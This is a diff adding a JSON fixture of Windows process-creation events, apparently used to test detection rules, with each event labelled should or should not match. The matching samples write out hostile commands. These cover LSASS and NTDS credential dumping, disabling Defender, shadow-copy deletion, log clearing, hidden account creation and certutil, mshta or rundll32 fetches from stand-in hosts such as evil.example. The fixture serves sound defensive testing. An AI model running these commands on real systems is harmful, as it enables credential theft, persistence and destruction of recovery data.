@@ -1,0 +1,612 @@
+[
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\net.exe",
+    "CommandLine": "net use \\\\192.0.2.20\\ADMIN$ /user:LAB\\admin",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_admin_share_access/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "cmd /c copy C:\\Users\\Public\\p.exe \\\\WS-007\\C$\\Windows\\Temp\\p.exe",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_admin_share_access/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "\"C:\\WINDOWS\\system32\\cmd.exe\" /c copy C:\\Windows\\win.ini \\127.0.0.1\\C$\\Windows\\Temp\\detectforge_sim.ini",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" ",
+    "OriginalFileName": "Cmd.Exe",
+    "Sample": "proc_admin_share_access/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\net.exe",
+    "CommandLine": "net use \\\\fileserver\\departments /persistent:yes",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_admin_share_access/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "cmd /c copy C:\\temp\\a.txt D:\\backup\\a.txt",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_admin_share_access/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "CommandLine": "certutil -urlcache -split -f http://198.51.100.7/a.exe a.exe",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_certutil_download/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "CommandLine": "\"C:\\WINDOWS\\system32\\certutil.exe\" -urlcache -split -f http://192.168.56.1:8000/robots.txt C:\\Users\\Public\\detectforge_sim.txt",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\Users\\Public\\simulations.ps1 -Run T1053.005,T1547.001,T1136.001,T1070.001,T1105",
+    "OriginalFileName": "CertUtil.exe",
+    "Sample": "proc_certutil_download/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "CommandLine": "certutil -store my",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_certutil_download/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell Set-MpPreference -DisableRealtimeMonitoring $true",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_defender_disable/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell Get-MpComputerStatus",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_defender_disable/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\net.exe",
+    "CommandLine": "net user support$ P@ssw0rd! /add",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_local_account_create/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\net.exe",
+    "CommandLine": "\"C:\\WINDOWS\\system32\\net.exe\" user dfsimuser /add",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\Users\\Public\\simulations.ps1 -Run T1053.005,T1547.001,T1136.001,T1070.001,T1105",
+    "OriginalFileName": "net.exe",
+    "Sample": "proc_local_account_create/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\net.exe",
+    "CommandLine": "net user administrator",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_local_account_create/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\net1.exe",
+    "CommandLine": "C:\\WINDOWS\\system32\\net1 user dfsimuser /add",
+    "ParentImage": "C:\\Windows\\System32\\net.exe",
+    "ParentCommandLine": "\"C:\\WINDOWS\\system32\\net.exe\" user dfsimuser /add",
+    "OriginalFileName": "net1.exe",
+    "Sample": "proc_local_account_create/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\net.exe",
+    "CommandLine": "\"C:\\WINDOWS\\system32\\net.exe\" user dfsimuser /delete",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\Users\\Public\\simulations.ps1 -Run T1053.005,T1547.001,T1136.001,T1070.001,T1105",
+    "OriginalFileName": "net.exe",
+    "Sample": "proc_local_account_create/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\net1.exe",
+    "CommandLine": "C:\\WINDOWS\\system32\\net1 user dfsimuser /delete",
+    "ParentImage": "C:\\Windows\\System32\\net.exe",
+    "ParentCommandLine": "\"C:\\WINDOWS\\system32\\net.exe\" user dfsimuser /delete",
+    "OriginalFileName": "net1.exe",
+    "Sample": "proc_local_account_create/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "CommandLine": "rundll32.exe C:\\windows\\System32\\comsvcs.dll, MiniDump 624 C:\\temp\\l.dmp full",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_lsass_comsvcs_minidump/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "CommandLine": "rundll32.exe shell32.dll,Control_RunDLL",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_lsass_comsvcs_minidump/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "CommandLine": "mshta.exe https://evil.example/payload.hta",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_mshta_remote/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "CommandLine": "mshta.exe C:\\apps\\legacy\\form.hta",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_mshta_remote/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\ntdsutil.exe",
+    "CommandLine": "ntdsutil \"ac i ntds\" \"ifm\" \"create full C:\\Windows\\Temp\\x\" q q",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_ntds_dump/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "cmd /c copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Windows\\NTDS\\ntds.dit C:\\Windows\\Temp\\n.dit",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_ntds_dump/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\ntdsutil.exe",
+    "CommandLine": "ntdsutil \"metadata cleanup\" q",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_ntds_dump/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "cmd /c dir C:\\Windows\\NTDS",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_ntds_dump/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "cmd.exe /c powershell -w hidden",
+    "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_office_spawns_shell/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "CommandLine": "WINWORD.EXE report.docx",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_office_spawns_shell/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_ps_encoded_command/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "\"C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIABkAGUAdABlAGMAdABmAG8AcgBnAGUALQBzAGkAbQA=",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" ",
+    "OriginalFileName": "PowerShell.EXE",
+    "Sample": "proc_ps_encoded_command/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell.exe Get-Process",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_ps_encoded_command/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell.exe -enc AAAA",
+    "ParentImage": "C:\\Windows\\CCM\\CcmExec.exe",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_ps_encoded_command/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "CommandLine": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections /t REG_DWORD /d 0 /f",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_rdp_enable/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\netsh.exe",
+    "CommandLine": "netsh advfirewall firewall set rule group=\"remote desktop\" new enable=Yes",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_rdp_enable/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell Set-ItemProperty -Path 'HKLM:\\System\\CurrentControlSet\\Control\\Terminal Server' -Name fDenyTSConnections -Value 0",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_rdp_enable/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "CommandLine": "reg query \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_rdp_enable/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\netsh.exe",
+    "CommandLine": "netsh advfirewall firewall show rule name=all",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_rdp_enable/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "CommandLine": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Upd /d C:\\Users\\Public\\a.exe",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_reg_run_key/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "CommandLine": "\"C:\\WINDOWS\\system32\\reg.exe\" add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v DetectForgeSim /t REG_SZ /d C:\\Users\\Public\\detectforge_sim.exe /f",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\Users\\Public\\simulations.ps1 -Run T1053.005,T1547.001,T1136.001,T1070.001,T1105",
+    "OriginalFileName": "reg.exe",
+    "Sample": "proc_reg_run_key/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "CommandLine": "reg query HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_reg_run_key/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "CommandLine": "\"C:\\WINDOWS\\system32\\reg.exe\" delete HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v DetectForgeSim /f",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\Users\\Public\\simulations.ps1 -Run T1053.005,T1547.001,T1136.001,T1070.001,T1105",
+    "OriginalFileName": "reg.exe",
+    "Sample": "proc_reg_run_key/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "CommandLine": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:https://evil.example/x.sct\")",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_rundll32_susp/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "CommandLine": "rundll32.exe C:\\Users\\Public\\update.dll,DllRegisterServer",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_rundll32_susp/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\SysWOW64\\rundll32.exe",
+    "CommandLine": "rundll32.exe C:\\Users\\user\\AppData\\Local\\Temp\\a.dll,Start",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_rundll32_susp/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "CommandLine": "\"C:\\WINDOWS\\system32\\rundll32.exe\" C:\\Users\\Public\\detectforge_sim.dll,DllRegisterServer",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" ",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "Sample": "proc_rundll32_susp/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "CommandLine": "rundll32.exe shell32.dll,Control_RunDLL desk.cpl",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_rundll32_susp/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "CommandLine": "rundll32.exe C:\\Users\\user\\AppData\\Local\\Microsoft\\Teams\\current\\ext.dll,Init",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_rundll32_susp/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "CommandLine": "schtasks /create /tn Updater /tr C:\\Users\\Public\\upd.exe /sc onlogon",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_schtasks_susp_path/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "CommandLine": "\"C:\\WINDOWS\\system32\\schtasks.exe\" /create /tn DetectForgeSim /tr C:\\Users\\Public\\detectforge_sim.exe /sc onlogon /ru SYSTEM /f",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\Users\\Public\\simulations.ps1 -Run T1053.005,T1547.001,T1136.001,T1070.001,T1105",
+    "OriginalFileName": "schtasks.exe",
+    "Sample": "proc_schtasks_susp_path/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "CommandLine": "schtasks /query /fo LIST",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_schtasks_susp_path/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "CommandLine": "schtasks /create /tn Backup /tr C:\\Windows\\System32\\backup.bat /sc daily",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_schtasks_susp_path/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "CommandLine": "\"C:\\WINDOWS\\system32\\schtasks.exe\" /delete /tn DetectForgeSim /f",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\Users\\Public\\simulations.ps1 -Run T1053.005,T1547.001,T1136.001,T1070.001,T1105",
+    "OriginalFileName": "schtasks.exe",
+    "Sample": "proc_schtasks_susp_path/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\vssadmin.exe",
+    "CommandLine": "vssadmin.exe delete shadows /all /quiet",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_shadow_copy_delete/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\bcdedit.exe",
+    "CommandLine": "bcdedit /set {default} recoveryenabled no",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_shadow_copy_delete/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\vssadmin.exe",
+    "CommandLine": "vssadmin list shadows",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_shadow_copy_delete/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\wevtutil.exe",
+    "CommandLine": "wevtutil cl Security",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_wevtutil_clear_logs/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\wevtutil.exe",
+    "CommandLine": "\"C:\\WINDOWS\\system32\\wevtutil.exe\" cl Microsoft-Windows-Bits-Client/Operational",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -File C:\\Users\\Public\\simulations.ps1 -Run T1053.005,T1547.001,T1136.001,T1070.001,T1105",
+    "OriginalFileName": "wevtutil.exe",
+    "Sample": "proc_wevtutil_clear_logs/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\wevtutil.exe",
+    "CommandLine": "wevtutil qe Security /c:5",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_wevtutil_clear_logs/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+    "CommandLine": "wmic /node:192.0.2.15 process call create \"cmd.exe /c C:\\Users\\Public\\p.exe\"",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_wmic_process_create/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='notepad.exe'}",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_wmic_process_create/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "LAB\\user",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "\"C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -Command \"Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='notepad.exe'} | Out-Null\"",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" ",
+    "OriginalFileName": "PowerShell.EXE",
+    "Sample": "proc_wmic_process_create/should_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+    "CommandLine": "wmic process list brief",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_wmic_process_create/should_not_match"
+  },
+  {
+    "Computer": "WS-001",
+    "User": "",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell Get-CimInstance Win32_Process",
+    "ParentImage": "",
+    "ParentCommandLine": "",
+    "OriginalFileName": "",
+    "Sample": "proc_wmic_process_create/should_not_match"
+  }
+]
